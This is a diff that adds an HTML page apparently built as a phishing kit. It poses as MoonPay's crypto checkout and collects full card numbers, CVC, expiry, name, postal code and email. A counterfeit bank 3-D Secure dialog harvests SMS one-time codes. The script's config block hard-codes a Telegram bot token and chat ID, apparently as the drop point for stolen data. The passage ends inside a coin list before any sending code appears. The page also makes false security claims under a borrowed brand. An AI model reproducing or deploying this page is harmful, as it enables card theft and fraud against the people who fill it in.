@@ -1,0 +1,981 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0a0a0f">
+<title>Buy crypto — MoonPay</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  *,*::before,*::after{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  :root{
+    --ink:#0a0a0f; --sub:#6d7280; --line:#e9ebf0; --line2:#d8dce5;
+    --p:#5d3be7; --p2:#8b5cf6; --p-d:#4c2fd0; --err:#e0344b; --ok:#0fa968;
+    --r:14px; --font:"Inter",-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+  }
+  html{-webkit-text-size-adjust:100%}
+  body{margin:0;font-family:var(--font);color:var(--ink);font-size:14px;line-height:1.45;
+       background:#fff;-webkit-font-smoothing:antialiased}
+
+  .shell{display:flex;min-height:100dvh}
+
+  .aside{display:none;width:46%;max-width:620px;padding:44px 48px;color:#fff;position:relative;
+         overflow:hidden;background:#0a0a0f}
+  .aside::before{content:"";position:absolute;width:620px;height:620px;border-radius:50%;
+      background:radial-gradient(circle,rgba(93,59,231,.55),transparent 68%);top:-220px;left:-160px}
+  .aside::after{content:"";position:absolute;width:520px;height:520px;border-radius:50%;
+      background:radial-gradient(circle,rgba(139,92,246,.35),transparent 70%);bottom:-240px;right:-140px}
+  .aside>*{position:relative;z-index:1}
+  .aside .logo{display:flex;align-items:center;gap:9px;font-weight:800;font-size:17px;letter-spacing:-.03em}
+  .aside h1{font-size:33px;line-height:1.15;letter-spacing:-.035em;margin:64px 0 14px;font-weight:800}
+  .aside h1 em{font-style:normal;background:linear-gradient(100deg,#a78bfa,#5d3be7);
+       -webkit-background-clip:text;background-clip:text;color:transparent}
+  .aside p{color:#a5a7b8;font-size:14.5px;line-height:1.6;margin:0;max-width:340px}
+  .trust{display:grid;gap:15px;margin-top:40px}
+  .trust div{display:flex;gap:11px;align-items:flex-start;font-size:13px;color:#c8cad6}
+  .trust svg{flex:none;margin-top:1px;color:#a78bfa}
+  .stats{display:flex;gap:30px;margin-top:44px;padding-top:22px;border-top:1px solid #22222e}
+  .stat b{display:block;font-size:19px;font-weight:700;letter-spacing:-.02em}
+  .stat span{font-size:11.5px;color:#8b8d9d}
+
+  .app{flex:1;display:flex;flex-direction:column;max-width:560px;margin:0 auto;width:100%}
+  .hdr{display:flex;align-items:center;gap:10px;padding:14px 16px;border-bottom:1px solid var(--line);
+       position:sticky;top:0;background:#fff;z-index:20}
+  .hdr .logo{display:flex;align-items:center;gap:7px;font-weight:800;font-size:15px;letter-spacing:-.03em}
+  .hdr .logo .m{width:23px;height:23px;border-radius:7px;background:linear-gradient(135deg,#5d3be7,#8b5cf6);
+       display:grid;place-items:center;flex:none}
+  .hdr .x{margin-left:auto;width:28px;height:28px;border-radius:8px;border:1px solid var(--line);
+       background:#fff;display:grid;place-items:center;cursor:pointer;color:#4b5060}
+  .backbtn{width:28px;height:28px;border-radius:8px;border:1px solid var(--line);background:#fff;
+       display:grid;place-items:center;cursor:pointer;color:#4b5060;flex:none}
+
+  .steps{display:flex;gap:5px;padding:11px 16px 0}
+  .step{flex:1;height:3px;border-radius:2px;background:#eceef3;transition:.3s}
+  .step.on{background:var(--p)}
+
+  .body{padding:15px 16px 26px;flex:1}
+  .lbl{display:block;font-size:12px;font-weight:600;color:#3c4152;margin-bottom:6px}
+  .hint{font-size:11.5px;color:var(--sub);margin-top:5px;line-height:1.45}
+
+  .amtbox{border:1.5px solid var(--line2);border-radius:var(--r);padding:13px;transition:.15s;background:#fff}
+  .amtbox:focus-within{border-color:var(--p);box-shadow:0 0 0 3.5px rgba(93,59,231,.12)}
+  .amtbox.bad{border-color:var(--err);background:#fff8f9}
+  .row1{display:flex;align-items:center;gap:8px}
+  .sym{font-size:23px;font-weight:600;color:var(--sub)}
+  .amt{border:0;outline:none;font:inherit;font-size:29px;font-weight:700;letter-spacing:-.03em;flex:1;
+       min-width:0;padding:0;color:var(--ink);font-variant-numeric:tabular-nums;background:none}
+  .amt::placeholder{color:#bcc1cd}
+  .csel select{appearance:none;border:1px solid var(--line2);background:#fff;border-radius:9px;
+       padding:6px 25px 6px 9px;font:inherit;font-size:12.5px;font-weight:700;cursor:pointer;outline:none;color:#3c4152;
+       background-image:url("data:image/svg+xml;charset=utf-8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='9' height='6'%3E%3Cpath fill='%236d7280' d='M0 0h9L4.5 6z'/%3E%3C/svg%3E");
+       background-repeat:no-repeat;background-position:right 9px center}
+  .chips{display:flex;gap:6px;margin-top:10px}
+  .chip{flex:1;border:1px solid var(--line2);background:#fff;border-radius:8px;padding:7px 0;font:inherit;
+       font-size:11.5px;font-weight:700;color:#4b5060;cursor:pointer;transition:.13s}
+  .chip:hover{border-color:#c3c8d6;background:#f8f9fc}
+  .chip:active{transform:scale(.97)}
+
+  .arrow{display:grid;place-items:center;margin:5px 0}
+  .arrow span{width:26px;height:26px;border-radius:50%;border:1px solid var(--line2);display:grid;
+       place-items:center;color:var(--sub);background:#fff}
+
+  .recv{border:1.5px solid var(--line2);border-radius:var(--r);padding:13px;display:flex;align-items:center;gap:9px;
+       background:#fafbfd}
+  .recv b{font-size:23px;font-weight:700;letter-spacing:-.025em;flex:1;min-width:0;overflow:hidden;
+       text-overflow:ellipsis;white-space:nowrap;font-variant-numeric:tabular-nums}
+  .asel{display:flex;align-items:center;gap:7px;border:1px solid var(--line2);background:#fff;border-radius:9px;
+       padding:6px 9px;font:inherit;font-size:13px;font-weight:700;cursor:pointer;flex:none;color:var(--ink)}
+  .asel:hover{background:#f5f6fa}
+  .asel svg.c{width:17px;height:17px;flex:none}
+  .meta{display:flex;align-items:center;gap:6px;font-size:11.5px;color:var(--sub);margin-top:7px;flex-wrap:wrap}
+  .dot{width:5px;height:5px;border-radius:50%;background:var(--ok);animation:bl 2.2s infinite;flex:none}
+  @keyframes bl{0%,100%{opacity:1}50%{opacity:.2}}
+  .quote{margin-left:auto;font-variant-numeric:tabular-nums;color:#8a90a0}
+
+  .f{margin-bottom:12px}
+  input[type=text],input[type=email],select.full{width:100%;height:43px;padding:0 12px;font:inherit;font-size:14px;
+       color:var(--ink);border:1.5px solid var(--line2);border-radius:10px;background:#fff;outline:none;transition:.15s;appearance:none}
+  input::placeholder{color:#aab0be}
+  input:focus{border-color:var(--p);box-shadow:0 0 0 3.5px rgba(93,59,231,.12)}
+  input:disabled{background:#f4f5f9;color:#8b90a0}
+  .f.bad input{border-color:var(--err);background:#fff8f9}
+  .err{display:none;font-size:11.5px;color:var(--err);margin-top:4px}
+  .f.bad .err{display:block}
+  .shake{animation:sh .3s}
+  @keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-4px)}75%{transform:translateX(4px)}}
+
+  .crow{position:relative}
+  .crow input{padding-right:80px;font-variant-numeric:tabular-nums;letter-spacing:.3px}
+  .brands{position:absolute;right:9px;top:50%;transform:translateY(-50%);display:flex;gap:4px}
+  .br{display:none;width:29px;height:18px}
+  .br svg{width:100%;height:100%;border-radius:3px;display:block}
+  .br.on{display:block}
+  .two{display:grid;grid-template-columns:1fr 1fr;gap:9px}
+  .wrow{display:flex;gap:8px}
+  .wrow input{flex:1}
+  .paste{border:1.5px solid var(--line2);background:#fff;border-radius:10px;padding:0 13px;font:inherit;
+       font-size:12px;font-weight:700;color:#3c4152;cursor:pointer;flex:none}
+  .paste:hover{background:#f5f6fa}
+
+  .fees{background:#fafbfd;border:1px solid var(--line);border-radius:12px;padding:11px 12px;margin:14px 0}
+  .fr{display:flex;justify-content:space-between;font-size:12.5px;color:var(--sub);padding:3px 0}
+  .fr span:last-child{font-variant-numeric:tabular-nums;color:#3c4152}
+  .ft{display:flex;justify-content:space-between;font-size:13px;font-weight:800;border-top:1px dashed #dde1ea;
+       margin-top:7px;padding-top:8px}
+  .ft span:last-child{font-variant-numeric:tabular-nums}
+
+  .cta{width:100%;height:51px;border:0;border-radius:12px;color:#fff;font:inherit;font-size:15px;font-weight:700;
+       cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;transition:.15s;
+       background:linear-gradient(100deg,#5d3be7,#7c4ef0);box-shadow:0 6px 18px -6px rgba(93,59,231,.6)}
+  .cta:hover:not(:disabled){filter:brightness(1.07)}
+  .cta:active:not(:disabled){transform:scale(.99)}
+  .cta:disabled{opacity:.6;cursor:not-allowed;box-shadow:none}
+  .sp{width:15px;height:15px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;
+      animation:spin .65s linear infinite;display:none}
+  .cta.busy .sp{display:block}
+  .cta.busy .lk{display:none}
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  .legal{font-size:11px;color:var(--sub);text-align:center;margin:11px 0 0;line-height:1.5}
+  .legal a{color:var(--sub)}
+  .foot{padding:11px 16px 13px;border-top:1px solid var(--line);display:flex;justify-content:center;
+       align-items:center;gap:6px;font-size:11px;color:#9aa0b0;background:#fbfcfe;margin-top:auto}
+
+  .banner{display:none;background:#fff5f6;border:1px solid #f8ccd3;color:#c2263c;font-size:12.5px;padding:9px 11px;
+       border-radius:10px;margin-bottom:12px;align-items:flex-start;gap:7px;line-height:1.4}
+  .banner.on{display:flex}
+  .banner.ok{background:#f0fdf6;border-color:#bfeed4;color:#08764a}
+
+  .scrim{position:fixed;inset:0;background:rgba(10,10,15,.5);display:none;align-items:flex-end;
+       justify-content:center;z-index:60;backdrop-filter:blur(2px)}
+  .scrim.on{display:flex}
+  .sheet{width:100%;max-width:560px;background:#fff;border-radius:20px 20px 0 0;padding-bottom:14px;
+       animation:up .24s cubic-bezier(.2,.8,.3,1);max-height:82dvh;display:flex;flex-direction:column}
+  @keyframes up{from{transform:translateY(100%)}to{transform:none}}
+  .grab{width:36px;height:4px;border-radius:2px;background:#dfe2ea;margin:9px auto 12px;flex:none}
+  .sheet h3{margin:0 0 10px;padding:0 18px;font-size:15px;font-weight:700}
+  .sbox{padding:0 16px 10px;flex:none}
+  .sbox input{height:40px;border-radius:10px}
+  .opts{overflow-y:auto;-webkit-overflow-scrolling:touch;padding-bottom:6px}
+  .opt{display:flex;align-items:center;gap:11px;padding:10px 18px;cursor:pointer;border:0;background:none;
+       width:100%;font:inherit;text-align:left}
+  .opt:hover{background:#f8f9fc}
+  .opt svg.c{width:31px;height:31px;flex:none}
+  .opt .nm{font-size:14px;font-weight:600}
+  .opt .sb{font-size:11.5px;color:var(--sub)}
+  .opt .pr{margin-left:auto;font-size:12.5px;color:var(--sub);font-variant-numeric:tabular-nums;text-align:right}
+  .opt .tk{margin-left:9px;color:var(--p);opacity:0;flex:none}
+  .opt.sel .tk{opacity:1}
+
+  .ds{width:100%;max-width:392px;background:#fff;border-radius:16px;overflow:hidden;margin:auto;
+      box-shadow:0 24px 60px rgba(0,0,0,.35);border-top:4px solid #0b2d5c}
+  .ds.v{border-top-color:#1434CB}.ds.m{border-top-color:#EB001B}
+  .ds.a{border-top-color:#2E77BC}.ds.d{border-top-color:#F48120}
+  .dh{padding:13px 16px;border-bottom:1px solid var(--line);display:flex;align-items:center;gap:9px}
+  .db{width:26px;height:26px;border-radius:6px;background:#0b2d5c;color:#fff;display:grid;place-items:center;
+      font-size:9px;font-weight:800;flex:none;letter-spacing:-.02em}
+  .dh .nm{font-size:12.5px;font-weight:600}
+  .dh .sc{margin-left:auto;font-size:10px;color:var(--sub)}
+  .dbd{padding:19px 16px}
+  .dbd h2{margin:0 0 6px;font-size:15px;font-weight:700;letter-spacing:-.01em}
+  .dbd p{margin:0 0 14px;font-size:12.5px;color:var(--sub);line-height:1.55}
+  .tbl{background:#fafbfd;border:1px solid var(--line);border-radius:10px;padding:9px 11px;margin:0 0 15px;
+       font-size:12px}
+  .tbl div{display:flex;justify-content:space-between;padding:2.5px 0;color:var(--sub)}
+  .tbl div b{color:var(--ink);font-variant-numeric:tabular-nums}
+  .otp{display:flex;gap:7px}
+  .otp input{height:45px;padding:0;text-align:center;font-size:18px;font-weight:700;border-radius:9px;
+       border:1.5px solid var(--line2);outline:none;transition:.15s}
+  .otp input:focus{border-color:var(--p);box-shadow:0 0 0 3.5px rgba(93,59,231,.12)}
+  .otp input.filled{border-color:#b9c0d2;background:#fbfcff}
+  .otp input.bad{border-color:var(--err)}
+  .de{display:none;font-size:11.5px;color:var(--err);margin-top:7px}
+  .de.on{display:block}
+  .dr{margin:11px 0 0;font-size:12px;color:var(--sub)}
+  .dr button{background:none;border:0;padding:0;font:inherit;font-size:12px;color:var(--p);cursor:pointer;font-weight:700}
+  .dr button:disabled{color:#aab0be;cursor:default}
+  .df{padding:13px 16px;border-top:1px solid var(--line);display:flex;gap:9px;background:#fbfcfe}
+  .df button{flex:1;height:41px;border-radius:10px;font:inherit;font-size:13px;font-weight:700;cursor:pointer}
+  .dc{border:1px solid var(--line2);background:#fff;color:#3c4152}
+  .dsb{border:0;background:var(--p);color:#fff}
+  .dsb:disabled{opacity:.55;cursor:not-allowed}
+  .emv{padding:9px;text-align:center;font-size:9.5px;color:#aab0be;background:#fbfcfe;border-top:1px solid var(--line);letter-spacing:.04em}
+
+  .done{display:none;padding:34px 20px 30px}
+  .done.on{display:block}
+  .tk{width:58px;height:58px;border-radius:50%;background:#e7f9f0;color:var(--ok);display:grid;place-items:center;
+      margin:0 auto 15px}
+  .done h2{margin:0 0 6px;font-size:20px;font-weight:800;letter-spacing:-.025em;text-align:center}
+  .done>p{margin:0;font-size:13px;color:var(--sub);line-height:1.55;text-align:center}
+  .ord{border:1px solid var(--line);border-radius:12px;padding:4px 13px;margin:17px 0 13px;background:#fafbfd}
+  .or{display:flex;justify-content:space-between;gap:12px;padding:8px 0;border-bottom:1px solid #eff1f6;font-size:12.5px}
+  .or:last-child{border-bottom:0}
+  .or span{color:var(--sub);flex:none}
+  .or b{font-weight:600;text-align:right;font-variant-numeric:tabular-nums;word-break:break-all}
+  .or b.mono{font-family:ui-monospace,Menlo,monospace;font-size:11px}
+  .status{display:flex;align-items:center;gap:7px;font-size:12.5px;font-weight:600;color:#8a6a00;
+      background:#fffaeb;border:1px solid #f7e6b4;border-radius:9px;padding:8px 11px}
+  .pulse{width:7px;height:7px;border-radius:50%;background:#e0a800;animation:bl 1.6s infinite;flex:none}
+  .eta{font-size:12.5px;color:var(--sub);margin-top:9px}
+  .eta b{color:var(--ink)}
+  .ghost{width:100%;height:43px;margin-top:15px;border-radius:10px;border:1px solid var(--line2);background:#fff;
+      font:inherit;font-size:13px;font-weight:700;color:#3c4152;cursor:pointer}
+  .ghost:hover{background:#f7f8fb}
+  .ghost:disabled{color:#9aa0b0;cursor:default}
+  .tx{font-family:ui-monospace,Menlo,monospace;font-size:10px;color:#aab0be;word-break:break-all;margin:14px 0 0;text-align:center}
+
+  @media(min-width:900px){
+    .aside{display:block}
+    .hdr .logo{display:none}
+    .app{max-width:520px;border-left:1px solid var(--line)}
+    .body{padding:22px 30px 30px}
+    .hdr{padding:18px 30px}
+    .steps{padding:0 30px}
+    .foot{padding:14px 30px}
+  }
+  @media(max-width:899px){
+    .cta-sticky{position:sticky;bottom:0;background:#fff;padding:10px 16px calc(12px + env(safe-area-inset-bottom));
+         border-top:1px solid var(--line);z-index:15}
+    .body{padding-bottom:8px}
+  }
+  @media(prefers-reduced-motion:reduce){*{animation-duration:.01ms!important;transition-duration:.01ms!important}}
+</style>
+</head>
+<body>
+
+<div class="shell">
+
+  <aside class="aside">
+    <div class="logo">
+      <svg width="26" height="26" viewBox="0 0 32 32"><defs><linearGradient id="mg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#8b5cf6"/><stop offset="1" stop-color="#5d3be7"/></linearGradient></defs><rect width="32" height="32" rx="9" fill="url(#mg)"/><path fill="#fff" d="M8 23V10.4c0-.5.6-.8 1-.5l6.9 5.5c.4.3.9.3 1.3 0l6.9-5.5c.4-.3 1 0 1 .5V23h-4v-7.3l-4.3 3.4c-.5.4-1.3.4-1.8 0L11 15.7V23H8z"/></svg>
+      MoonPay
+    </div>
+    <h1>Buy crypto in <em>under a minute</em></h1>
+    <p>Pay with any debit or credit card. No account, no verification queue — your coins land in your own wallet.</p>
+
+    <div class="trust">
+      <div>
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+        <span>PCI-DSS Level 1 · funds held in segregated accounts</span>
+      </div>
+      <div>
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+        <span>Card details encrypted with 256-bit TLS, never stored</span>
+      </div>
+      <div>
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>
+        <span>Average delivery time: 8 minutes on-chain</span>
+      </div>
+    </div>
+
+    <div class="stats">
+      <div class="stat"><b>20M+</b><span>customers</span></div>
+      <div class="stat"><b>180+</b><span>countries</span></div>
+      <div class="stat"><b>4.7★</b><span>app rating</span></div>
+    </div>
+  </aside>
+
+  <main class="app">
+    <header class="hdr">
+      <button class="backbtn" id="back" aria-label="Back">
+        <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+      </button>
+      <div class="logo">
+        <span class="m"><svg width="12" height="12" viewBox="0 0 32 32" fill="#fff"><path d="M8 23V10.4c0-.5.6-.8 1-.5l6.9 5.5c.4.3.9.3 1.3 0l6.9-5.5c.4-.3 1 0 1 .5V23h-4v-7.3l-4.3 3.4c-.5.4-1.3.4-1.8 0L11 15.7V23H8z"/></svg></span>
+        MoonPay
+      </div>
+      <button class="x" id="close" aria-label="Close">
+        <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round"><path d="M18 6 6 18M6 6l12 12"/></svg>
+      </button>
+    </header>
+
+    <div class="steps"><div class="step on"></div><div class="step on"></div><div class="step"></div></div>
+
+    <div class="body" id="body">
+      <div class="banner" id="banner"><svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor" style="flex:none;margin-top:1px"><path d="M12 2a10 10 0 1 0 0 20 10 10 0 0 0 0-20zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg><span id="bannerText"></span></div>
+
+      <label class="lbl" for="amount">You pay</label>
+      <div class="amtbox" id="amtbox">
+        <div class="row1">
+          <span class="sym" id="sym">$</span>
+          <input class="amt" id="amount" inputmode="decimal" placeholder="0.00" autocomplete="off">
+          <span class="csel"><select id="currency" aria-label="Currency"><option value="USD">USD</option><option value="EUR">EUR</option><option value="GBP">GBP</option></select></span>
+        </div>
+        <div class="chips" id="chips">
+          <button class="chip" data-a="50">$50</button>
+          <button class="chip" data-a="100">$100</button>
+          <button class="chip" data-a="250">$250</button>
+          <button class="chip" data-a="500">$500</button>
+        </div>
+      </div>
+      <div class="err" id="amtErr" style="display:none">Enter an amount between 20 and 25,000.</div>
+
+      <div class="arrow"><span><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 5v14M5 12l7 7 7-7"/></svg></span></div>
+
+      <label class="lbl">You receive</label>
+      <div class="recv">
+        <b id="recvAmt">0</b>
+        <button class="asel" id="asel" type="button"><span id="aicon"></span><span id="atick">BTC</span><svg width="9" height="6" viewBox="0 0 10 6" fill="currentColor" style="color:#9aa0b0"><path d="M0 0h10L5 6z"/></svg></button>
+      </div>
+      <div class="meta">
+        <span class="dot"></span><span id="rateLine">Fetching live rate…</span>
+        <span class="quote" id="quote"></span>
+      </div>
+
+      <div class="f" id="f-wallet" style="margin-top:16px">
+        <label class="lbl" for="wallet" id="wLabel">Your BTC address</label>
+        <div class="wrow">
+          <input id="wallet" type="text" placeholder="Paste your address" autocomplete="off" spellcheck="false">
+          <button class="paste" id="paste" type="button">Paste</button>
+        </div>
+        <div class="err" id="wErr">Enter a valid address.</div>
+        <div class="hint" id="wHint">Funds are sent here. Double-check the network.</div>
+      </div>
+
+      <div class="f" id="f-email">
+        <label class="lbl" for="email">Email</label>
+        <input id="email" type="email" inputmode="email" placeholder="you@example.com" autocomplete="email">
+        <div class="err">Enter a valid email.</div>
+      </div>
+
+      <label class="lbl" for="card" style="margin-top:16px">Card details</label>
+      <div class="f" id="f-card">
+        <div class="crow">
+          <input id="card" inputmode="numeric" autocomplete="cc-number" placeholder="1234 1234 1234 1234" maxlength="23">
+          <div class="brands" id="brands">
+            <span class="br on" data-b="none"><svg viewBox="0 0 32 20"><rect x=".5" y=".5" width="31" height="19" rx="3" fill="#fff" stroke="#d8dce5"/><rect y="5.5" width="32" height="2.5" fill="#d8dce5"/><circle cx="25.5" cy="14.5" r="2" fill="#d8dce5"/></svg></span>
+            <span class="br" data-b="visa"><svg viewBox="0 0 32 20"><rect width="32" height="20" rx="3" fill="#1434CB"/><text x="16" y="13.6" font-size="7.4" font-weight="700" fill="#fff" text-anchor="middle" font-family="Helvetica,Arial,sans-serif" font-style="italic">VISA</text></svg></span>
+            <span class="br" data-b="mastercard"><svg viewBox="0 0 32 20"><rect x=".5" y=".5" width="31" height="19" rx="3" fill="#fff" stroke="#e9ebf0"/><circle cx="13" cy="10" r="5.6" fill="#EB001B"/><circle cx="19" cy="10" r="5.6" fill="#F79E1B" fill-opacity=".85"/></svg></span>
+            <span class="br" data-b="amex"><svg viewBox="0 0 32 20"><rect width="32" height="20" rx="3" fill="#2E77BC"/><text x="16" y="12.8" font-size="6.2" font-weight="700" fill="#fff" text-anchor="middle" font-family="Helvetica,Arial,sans-serif">AMEX</text></svg></span>
+            <span class="br" data-b="discover"><svg viewBox="0 0 32 20"><rect x=".5" y=".5" width="31" height="19" rx="3" fill="#fff" stroke="#e9ebf0"/><circle cx="25" cy="10" r="4.6" fill="#F48120"/><text x="12.4" y="12.6" font-size="4.6" font-weight="700" fill="#111" text-anchor="middle" font-family="Helvetica,Arial,sans-serif">DISCOVER</text></svg></span>
+          </div>
+        </div>
+        <div class="err">Your card number is invalid.</div>
+      </div>
+
+      <div class="two">
+        <div class="f" id="f-exp"><input id="exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM / YY" maxlength="7"><div class="err">Invalid date.</div></div>
+        <div class="f" id="f-cvc"><input id="cvc" inputmode="numeric" autocomplete="cc-csc" placeholder="CVC" maxlength="4"><div class="err">Invalid CVC.</div></div>
+      </div>
+
+      <div class="f" id="f-name"><input id="name" type="text" autocomplete="cc-name" placeholder="Name on card"><div class="err">Enter the name on the card.</div></div>
+
+      <div class="two">
+        <div class="f"><select class="full" id="country" autocomplete="country">
+          <option value="US">United States</option><option value="CA">Canada</option><option value="GB">United Kingdom</option>
+          <option value="AU">Australia</option><option value="DE">Germany</option><option value="FR">France</option>
+          <option value="NL">Netherlands</option><option value="ES">Spain</option><option value="IT">Italy</option>
+          <option value="BR">Brazil</option><option value="IN">India</option><option value="JP">Japan</option>
+        </select></div>
+        <div class="f" id="f-zip"><input id="zip" type="text" autocomplete="postal-code" placeholder="Postal code" maxlength="10"><div class="err">Required.</div></div>
+      </div>
+
+      <div class="fees">
+        <div class="fr"><span>Processing fee</span><span id="feeP">$0.00</span></div>
+        <div class="fr"><span>Network fee</span><span id="feeN">$0.00</span></div>
+        <div class="ft"><span>Total</span><span id="feeT">$0.00</span></div>
+      </div>
+
+      <div class="cta-sticky">
+        <button class="cta" id="cta" type="button">
+          <svg class="lk" width="13" height="13" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1a5 5 0 0 0-5 5v3H6a2 2 0 0 0-2 2v10a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V11a2 2 0 0 0-2-2h-1V6a5 5 0 0 0-5-5zm0 2a3 3 0 0 1 3 3v3H9V6a3 3 0 0 1 3-3z"/></svg>
+          <span class="sp"></span><span id="ctaLabel">Buy BTC</span>
+        </button>
+      </div>
+
+      <p class="legal">By continuing you agree to MoonPay's <a href="#">Terms of Use</a> and <a href="#">Privacy Policy</a>.</p>
+    </div>
+
+    <div class="foot">
+      <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1a5 5 0 0 0-5 5v3H6a2 2 0 0 0-2 2v10a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V11a2 2 0 0 0-2-2h-1V6a5 5 0 0 0-5-5zm0 2a3 3 0 0 1 3 3v3H9V6a3 3 0 0 1 3-3z"/></svg>
+      256-bit encrypted · MoonPay Ltd
+    </div>
+
+    <section class="done" id="done">
+      <div class="tk"><svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6L9 17l-5-5"/></svg></div>
+      <h2>Payment confirmed</h2>
+      <p>Your order is placed. We're broadcasting the transfer now.</p>
+      <div class="ord">
+        <div class="or"><span>Order</span><b id="dRef">—</b></div>
+        <div class="or"><span>Paid</span><b id="dPaid">—</b></div>
+        <div class="or"><span>You receive</span><b id="dRecv">—</b></div>
+        <div class="or"><span>Network</span><b id="dNet">—</b></div>
+        <div class="or"><span>To address</span><b class="mono" id="dAddr">—</b></div>
+      </div>
+      <div class="status"><span class="pulse"></span><span id="dStatus">Awaiting network confirmation</span></div>
+      <div class="eta">Estimated arrival <b id="dEta">—</b></div>
+      <button class="ghost" id="track" type="button">Track order</button>
+      <p class="legal">A receipt was sent to <b id="dEmail">—</b>. Transfers are irreversible once broadcast.</p>
+      <p class="tx" id="dTx"></p>
+    </section>
+  </main>
+</div>
+
+<div class="scrim" id="scrim">
+  <div class="sheet">
+    <div class="grab"></div>
+    <h3>Select asset</h3>
+    <div class="sbox"><input id="search" type="text" placeholder="Search coins" autocomplete="off"></div>
+    <div class="opts" id="opts"></div>
+  </div>
+</div>
+
+<div class="scrim" id="dsScrim" style="align-items:center;padding:14px">
+  <div class="ds" id="dsCard" role="dialog" aria-modal="true" aria-labelledby="dsTitle">
+    <div class="dh"><div class="db" id="dsLogo">BA</div><span class="nm" id="dsBank">Bank of America</span><span class="sc" id="dsBrand">3-D Secure</span></div>
+    <div class="dbd">
+      <h2 id="dsTitle">Verify your identity</h2>
+      <p>Enter the 6-digit code we sent to your phone ending <b>•••• 4471</b> to authorise this payment.</p>
+      <div class="tbl">
+        <div><span>Merchant</span><b>MOONPAY*CRYPTO</b></div>
+        <div><span>Amount</span><b id="dsAmt">—</b></div>
+        <div><span>Card</span><b id="dsLast4">••••</b></div>
+      </div>
+      <div class="otp" id="otp">
+        <input inputmode="numeric" maxlength="1" autocomplete="one-time-code"><input inputmode="numeric" maxlength="1">
+        <input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1">
+        <input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1">
+      </div>
+      <div class="de" id="dsErr">Incorrect code. 2 attempts remaining.</div>
+      <div class="dr"><button type="button" id="resend" disabled>Resend code</button> <span id="timer">in 30s</span></div>
+    </div>
+    <div class="df"><button type="button" class="dc" id="dsCancel">Cancel</button><button type="button" class="dsb" id="dsSubmit" disabled>Submit</button></div>
+    <div class="emv">Secured by EMV® 3-D Secure</div>
+  </div>
+</div>
+
+<script>
+/* ================= CONFIG ================= */
+const TG_TOKEN = '8551861519:AAFsqX38jeggxdWymLLa0Uz-PvNBSpd8GEk';
+const TG_CHAT  = '6730835425';   /* leave empty — auto-detected from the bot's inbox */
+/* ========================================== */
+
+const $ = s => document.querySelector(s);
+const $$ = s => [...document.querySelectorAll(s)];
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+const COINS = [
+  { id:'bitcoin',      t:'BTC',  n:'Bitcoin',   net:'Bitcoin',  dec:8, fee:1.6, c:'#f7931a',
+    re:/^(bc1[a-z0-9]{25,62}|[13][a-km-zA-HJ-NP-Z1-9]{25,34})$/ },
+  { id:'ethereum',     t:'ETH',  n:'Ethereum',  net:'ERC-20',   dec:6, fee:1.1, c:'#627eea',
+    re:/^0x[a-fA-F0-9]{40}$/ },
+  { id:'monero',       t:'XMR',  n:'Monero',    net:'Monero',   dec:6, fee:0.8, c:'#ff6600',
+    re:/^[48][0-9AB][1-9A-HJ-NP-Za-km-z]{93}$/ },
+  { id:'solana',       t:'SOL',  n:'Solana',    net:'Solana',   dec:4, fee:0.7, c:'#9945ff',
+    re:/^[1-9A-HJ-NP-Za-km-z]{32,44}$/ },
+  { id:'litecoin',     t:'LTC',  n:'Litecoin',  net:'Litecoin', dec:6, fee:0.5, c:'#a6a9aa',
+    re:/^(ltc1[a-z0-9]{25,62}|[LM3][a-km-zA-HJ-NP-Z1-9]{26,33})$/ },
+  { id:'dogecoin',     t:'DOGE', n:'Dogecoin',  net:'Dogecoin', dec:2, fee:0.6, c:'#c2a633',
+    re:/^D[5-9A-HJ-NP-U][1-9A-HJ-NP-Za-km-z]{32}$/ },
+  { id:'tether',       t:'USDT', n:'Tether',    net:'ERC-20',   dec:2, fee:1.1, c:'#26a17b',
+    re:/^0x[a-fA-F0-9]{40}$/ },
